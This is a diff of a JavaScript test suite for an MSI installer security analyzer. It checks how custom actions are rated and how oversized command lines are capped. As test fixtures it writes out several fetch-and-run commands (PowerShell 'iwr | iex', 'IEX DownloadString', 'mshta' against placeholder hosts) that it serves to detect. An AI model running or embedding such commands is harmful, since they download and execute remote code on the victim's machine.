@@ -62,7 +62,9 @@ test('a WiX QuietExec action is rated for the command line its property holds', 
   ];
   const a = r._assessCustomAction(rows[1], { props: new Map(), binaries: new Map(), rows, helperCache: new Map() });
   assert.equal(a.severity, 'critical');
-  assert.match(a.note, /runs: powershell -nop/);
+  assert.equal(a.command, 'powershell -nop -c "iwr https://x.invalid/p.ps1 | iex"');
+  assert.equal(a.fact.runs, a.command);
+  assert.match(a.note, /Binary\.WixCA is not in the package/);
   assert.equal(r._assessCustomAction(rows[0], { props: new Map(), binaries: new Map(), rows, helperCache: new Map() }), null,
     'setting a property runs nothing');
 });
@@ -103,8 +105,106 @@ test('the fixture database decodes, and its custom actions decide the tier', () 
   assert.match(Buffer.from(inline.read()).toString('utf8'), /WScript\.Shell/);
 });
 
+// The fixture's database with its CustomAction table replaced by `rows`.
+function withRows(rows) {
+  const m = new ctx.MsiRenderer();
+  const table = m._readTable.bind(m);
+  m._readTable = (ole, db, name) => (name === 'CustomAction' ? rows : table(ole, db, name));
+  return m.analyzeForSecurity(ab(read('windows-installers/script-custom-action.msi')), 'x.msi');
+}
+
 test('being an installer is not a verdict: no custom actions, no rating', () => {
   const f = r.analyzeForSecurity(ab(read('windows-installers/example.msi')), 'e.msi');
   assert.equal(f.risk, 'low');
   assert.ok(!f.externalRefs.some(x => ['high', 'critical'].includes(x.severity)));
+});
+
+test('a custom action\'s command line is whole: the indicator\'s value, the facts, its URLs; the count says what is not listed', () => {
+  const ctx2 = loadModules(
+    ['vendor/tldts.min.js', 'src/constants.js', 'src/util/url-normalize.js', 'src/ioc-extract.js', 'src/renderer-helpers.js',
+      'src/inner-files.js', 'src/renderers/ole-cfb-parser.js', 'src/renderers/msi-renderer.js'],
+    { expose: ['MsiRenderer', 'IOC'] },
+  );
+  const f = new ctx2.MsiRenderer().analyzeForSecurity(ab(read('windows-installers/script-custom-action.msi')), 'x.msi');
+  const all = (f.externalRefs || []).concat(f.interestingStrings || []);
+  const whole = '"[System64Folder]WindowsPowerShell\\v1.0\\powershell.exe" -NoProfile -WindowStyle Hidden -Command "IEX (New-Object Net.WebClient).DownloadString(\'https://stage.example.invalid/update.ps1\')"';
+  const cl = all.filter(x => x.type === ctx2.IOC.COMMAND_LINE);
+  assert.ok(cl.some(x => x.url === whole), 'the command line as the value: ' + JSON.stringify(cl.map(x => x.url)));
+  for (const x of cl) assert.doesNotMatch(x.url, /CustomAction "|flags=\[|·/, 'no Loupe words in a value');
+  assert.ok(cl.some(x => /^CustomAction "RunPayload" · /.test(x.note || '')), 'Loupe\'s words are the note');
+  assert.ok(all.some(x => x.type === ctx2.IOC.URL && x.url === 'https://stage.example.invalid/update.ps1'), 'its URL');
+  assert.equal(f.msiCustomActions.find(a => a.action === 'RunPayload').runs, whole);
+  assert.equal(f.metadata.customActionCount, 5);
+  assert.equal(f.metadata.customActionsNotListed, '2 that set a property or a directory (they run nothing)');
+  // An action that runs no command line is a finding, not a Command Line.
+  assert.ok(all.some(x => x.type === 'Pattern' && /^CustomAction "Cleanup"/.test(x.url)));
+});
+
+test('hostile: a 10 MB custom-action command line is cut at the cap, and said', () => {
+  const big = 'powershell -c "iwr https://x.invalid/a | iex" ' + 'A'.repeat(10 * 1024 * 1024);
+  const t0 = Date.now();
+  const a = r._assessCustomAction({ Action: 'Big', Type: 0x22, Source: 'TempFolder', Target: big }, { props: new Map(), binaries: new Map(), rows: [], helperCache: new Map() });
+  assert.ok(Date.now() - t0 < 5000, 'time ' + (Date.now() - t0));
+  assert.equal(a.command.length, 64 * 1024);
+  assert.match(a.note, new RegExp('the command line is cut at 65,536 of ' + big.length.toLocaleString('en-US') + ' characters'));
+  assert.equal(a.severity, 'critical');
+});
+
+test('hostile: 5,000 set-property rows sharing one 120 KB string build no string past the cap', () => {
+  const big = 'powershell -c "iex(iwr http://q.example.invalid/a)" ' + 'B'.repeat(120 * 1000);
+  const rows = [{ Action: 'RunPayload', Type: 0x0C01, Source: 'WixCA', Target: 'WixQuietExec64' }];
+  for (let i = 0; i < 5000; i++) rows.push({ Action: 'Set' + i, Type: 0x33, Source: 'RunPayload', Target: big });
+  const ctx = { props: new Map(), binaries: new Map(), rows, helperCache: new Map() };
+  const t0 = Date.now();
+  const a = r._assessCustomAction(rows[0], ctx);
+  assert.ok(Date.now() - t0 < 5000, 'time ' + (Date.now() - t0));
+  assert.equal(a.command.length, 64 * 1024);
+  assert.equal(a.severity, 'critical');
+  const whole = 5000 * big.length + 4999 * 3;
+  assert.match(a.note, new RegExp('the command line is cut at 65,536 of ' + whole.toLocaleString('en-US') + ' characters'));
+  // The same through a script property and a program's arguments.
+  const s = r._assessCustomAction({ Action: 'Js', Type: 0x35, Source: 'RunPayload', Target: '' }, ctx);
+  assert.ok(s.script && s.script.text.length <= 64 * 1024 + 3);
+  const p = r._assessCustomAction({ Action: 'Exe', Type: 0x32, Source: 'P', Target: big }, Object.assign({}, ctx, { props: new Map([['P', big]]) }));
+  assert.equal(p.command.length, 64 * 1024);
+  assert.match(p.note, new RegExp('of ' + (2 * big.length + 1).toLocaleString('en-US') + ' characters'));
+});
+
+test('a command line is rated on all it keeps; past the cap the analysis says the rest was not rated', () => {
+  const ctx = { props: new Map(), binaries: new Map(), rows: [], helperCache: new Map() };
+  // 9,000 blanks before mshta and a URL: still downloads and runs.
+  const pad = r._assessCustomAction({ Action: 'Pad', Type: 0x22, Source: 'TempFolder', Target: ' '.repeat(9000) + 'mshta http://evil.example.invalid/a.hta' }, ctx);
+  assert.equal(pad.severity, 'critical');
+  assert.equal(pad.cutFrom, 0);
+  // Hostile: shapes the patterns retry on, 64 KiB each, rated fast.
+  const K = 64 * 1024;
+  for (const t of ['-c' + ' '.repeat(K), '\\\\' + 'a'.repeat(K), '-enc' + 'a'.repeat(K), ' /c' + ' '.repeat(K),
+    'start' + ' /x'.repeat(K / 3), ('-c ' + ' '.repeat(100)).repeat(600), 'powershell' + ' -e '.repeat(K / 4)]) {
+    const t0 = Date.now();
+    r._assessCommandLine(t.slice(0, K));
+    assert.ok(Date.now() - t0 < 500, JSON.stringify(t.slice(0, 12)) + ': ' + (Date.now() - t0) + ' ms');
+  }
+  // Past the cap: the analysis says the rest was not rated.
+  const big = r._assessCustomAction({ Action: 'Big', Type: 0x22, Source: 'TempFolder', Target: 'x'.repeat(K + 10) }, ctx);
+  assert.equal(big.cutFrom, K + 10);
+  const f = withRows([{ Action: 'Big', Type: 0x22, Source: 'TempFolder', Target: 'x'.repeat(K + 10) }]);
+  assert.ok(f.externalRefs.some(x => x.severity === 'medium'
+    && /^Analysis incomplete: the command line of custom action "Big" was rated on its first 65,536 characters \(the rest of its 65,546 was not read\)$/.test(x.url)),
+  JSON.stringify(f.externalRefs.map(x => x.url)).slice(0, 600));
+});
+
+test('a table of 100,000 custom actions is counted as the table holds them, not as far as the reader reads', () => {
+  const rows = [];
+  for (let i = 0; i < 5000; i++) rows.push({ Action: 'A' + i, Type: 0x22, Source: 'INSTALLDIR', Target: 'app.exe /q' });
+  rows.total = 100000;
+  const f = withRows(rows);
+  assert.equal(f.metadata.customActionCount, 100000);
+  assert.equal(f.metadata.customActionsNotListed, '99,500 past the first 500');
+  // The reader's count: a CustomAction stream of 100,000 rows read as 5,000.
+  const m = new ctx.MsiRenderer();
+  const cols = [{ name: 'Action', type: 0x0502 }, { name: 'Type', type: 0x0502 }];
+  m._findMsiStream = () => new Uint8Array(100000 * 4);
+  const t = m._readTable({}, { columns: new Map([['CustomAction', cols]]), ref: 2, str: () => null, i2: () => 1 }, 'CustomAction');
+  assert.equal(t.length, 5000);
+  assert.equal(t.total, 100000);
 });
